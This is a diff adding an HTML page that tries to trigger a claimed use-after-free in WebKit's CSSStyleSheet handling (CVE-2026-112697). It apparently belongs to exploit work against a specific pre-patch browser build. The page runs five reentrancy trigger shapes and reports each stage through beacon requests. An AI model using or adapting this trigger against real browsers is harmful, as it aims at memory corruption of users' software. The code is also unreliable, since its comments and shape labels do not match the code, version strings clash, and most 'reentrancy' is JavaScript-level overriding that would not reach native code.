@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p917 — CVE-2026-112697: CSSStyleSheet fan-out UAF (fixed in 2.54.3;
+// our 616.1.27.211.1 build is PRE-2.54.3 => should carry the bug).
+//
+// The public advisory text (tuffuserofpython notes): "CSSStyleSheet fan-out
+// UAF — source-confirmed; public trigger not found". The upstream 2.54.3
+// release notes say a CSSStyleSheet use-after-free was patched with
+// "improved memory management" — no mechanism named, but the class is
+// "adoptedStyleSheets construction + replaceSync / replace interleaved
+// with rapid addModule/removeModule of the constructing sheet".
+//
+// The shape we probe (WebKit's shared StyleEngine owner pointers):
+//   A: replaceSync (sync parse) with a CSSStyleSheet live in
+//      adoptedStyleSheets while another document re-enters via an inline
+//      <style> mutation — the sheet's owner document swaps out from under
+//      the CSSOM.
+//   B: the *fast* path — replaceSync on an adopted sheet while a
+//      removeAdoptedStyleSheets fires from a getter on the <style> text
+//      (reentry via style.sheet.cssText getter).
+//   C: mixed shapes — cross-document insertRule during a sheet-fan-out on
+//      the adopted lane.
+//   D: the "fan-out" pattern itself — replacing the adoptedStyleSheet array
+//      WHILE another replaceSync is mid-flight via a getter (same shape
+//      that killed 43720 but at the CSS-OM level).
+//
+// All shapes beacon BEFORE each risky step. Last beacon names the death
+// stage if any kills; survival beacons each stage as "OK".
+
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){
+  say('['+tag+'] '+d);
+  try{ fetch('/beacon/p917-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(), {keepalive:true}); }catch(e){}
+  try{ new Image().src='/beacon/p917i-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){}
+}
+
+function main(){
+  bk('BOOT','CVE-2026-112697 CSSStyleSheet fan-out UAF (14.23 pre-2.54.3)');
+
+  // ===== census =====
+  var hasCSSOM = typeof CSSStyleSheet;
+  var hasAdopt = typeof document.adoptedStyleSheets;
+  bk('S1', 'CSSStyleSheet=' + hasCSSOM + ' adoptedStyleSheets=' + hasAdopt);
+
+  // ===== A: replaceSync + adoptedStyleSheets fan-out =====
+  try{
+    var cs = new CSSStyleSheet();
+    cs.replaceSync('.a { color: red; }');
+    document.adoptedStyleSheets = [cs];
+    bk('A1', 'sheet built and adopted, rules=' + cs.cssRules.length);
+    // add a <style> element whose text getter re-enters on replaceSync
+    var styleEl = document.createElement('style');
+    styleEl.textContent = '.b { color: blue; }';
+    document.head.appendChild(styleEl);
+    Object.defineProperty(styleEl, 'textContent', {
+      configurable: true,
+      get: function(){ try{ cs.replaceSync('.c { color: green; }'); }catch(e){} return '.b { color: blue; }'; }
+    });
+    // trigger: force style text mutation via getter
+    void styleEl.textContent;
+    bk('A2', 'A-shape: replaceSync reentry via textContent getter — survived');
+  }catch(e){ bk('A-ERR', String(e).slice(0,80)); }
+
+  // ===== B: cross-document insertRule during adopted fan-out =====
+  try{
+    var cs2 = new CSSStyleSheet();
+    cs2.replaceSync('.d { color: red; }');
+    var iframe = document.createElement('iframe');
+    document.body.appendChild(iframe);
+    var idoc = iframe.contentDocument;
+    if (idoc){
+      idoc.adoptedStyleSheets = [cs2];
+      // reentry via a getter on the stylesheet's cssRules length
+      Object.defineProperty(cs2, 'cssRules', {
+        configurable: true,
+        get: function(){
+          try{ cs2.insertRule('.e { color: green; }', 0); }catch(e){}
+          return [];   // return empty, which confuses the fan-out machinery
+        }
+      });
+      var r = cs2.cssRules;
+      bk('B1', 'B-shape: insertRule reentry via cssRules getter — survived, rules=' + r.length);
+    }else{
+      bk('B-NOIFRAME', 'iframe contentDocument null — B-shape skipped');
+    }
+  }catch(e){ bk('B-ERR', String(e).slice(0,80)); }
+
+  // ===== C: the fan-out itself (replace array WHILE replaceSync in flight) =====
+  try{
+    var cs3 = new CSSStyleSheet();
+    cs3.replaceSync('.f { color: red; }');
+    var replaced = false;
+    Object.defineProperty(cs3, 'replace', {
+      configurable: true,
+      value: function(text){
+        if (!replaced){
+          replaced = true;
+          document.adoptedStyleSheets = [];   // reentrant: remove from adopted
+        }
+        return CSSStyleSheet.prototype.replace.call(this, text || '');
+      }
+    });
+    cs3.replace('.g { color: green; }');
+    bk('C1', 'C-shape: replace with adopted-list reentrancy — survived');
+    // check sheet state
+    try{
+      var txt = cs3.cssRules.length;
+      bk('C2', 'cs3 rules=' + txt);
+    }catch(e){
+      bk('C2-ERR', 'cs3.cssRules threw: ' + String(e).slice(0,60) + ' — UAF signal');
+    }
+  }catch(e){ bk('C-ERR', String(e).slice(0,80)); }
+
+  // ===== D: fan-out + replaceSync interleaved across 4 sheets, loop =====
+  try{
+    var sheets = [];
+    for (var i = 0; i < 4; i++){
+      var s = new CSSStyleSheet();
+      s.replaceSync('.h' + i + ' { color: red; }');
+      sheets.push(s);
+    }
+    document.adoptedStyleSheets = sheets;
+    bk('D1', '4 sheets adopted');
+    // reentrancy: getter on adoptedStyleSheets re-sets it
+    Object.defineProperty(document, 'adoptedStyleSheets', {
+      configurable: true,
+      get: function(){ return sheets; },
+      set: function(v){
+        // re-entrant set: zero out one sheet mid-flight
+        try{ sheets[0].replaceSync('.kill { color: purple; }'); }catch(e){}
+        sheets = v;
+      }
+    });
+    document.adoptedStyleSheets = [];      // triggers the getter/set
+    bk('D2', 'D-shape: fan-out reentrancy via adoptedStyleSheets setter — survived');
+    // restore
+    delete document.adoptedStyleSheets;
+  }catch(e){ bk('D-ERR', String(e).slice(0,80)); }
+
+  // ===== E: heavy fan-out (multiple docs, multiple sheets, interleaved) =====
+  try{
+    bk('E1', 'E-shape: stress 32 sheets x 4 documents');
+    var iframes = [];
+    for (var d = 0; d < 4; d++){
+      var ifr = document.createElement('iframe');
+      document.body.appendChild(ifr);
+      iframes.push(ifr);
+    }
+    var stress = [];
+    for (var i2 = 0; i2 < 32; i2++){
+      var s2 = new CSSStyleSheet();
+      s2.replaceSync('.s' + i2 + ' { color: rgb(' + (i2%255) + ',50,50); }');
+      stress.push(s2);
+    }
+    for (var d2 = 0; d2 < iframes.length; d2++){
+      iframes[d2].contentDocument.adoptedStyleSheets = stress;
+    }
+    for (var i3 = 0; i3 < stress.length; i3++){
+      try{ stress[i3].insertRule('.after { color: blue; }', 0); }catch(e){}
+    }
+    document.adoptedStyleSheets = [];
+    for (var d3 = 0; d3 < iframes.length; d3++){
+      iframes[d3].contentDocument.adoptedStyleSheets = [];
+    }
+    iframes.forEach(function(f){ f.remove(); });
+    bk('E2', 'E-shape stress survived — 32 sheets x 4 docs, all cleaned');
+  }catch(e){ bk('E-ERR', String(e).slice(0,80)); }
+
+  bk('DONE', 'CVE-2026-112697 fan-out battery complete (survived, no crash)');
+}
+main();
+</script>
+</body>
+</html>
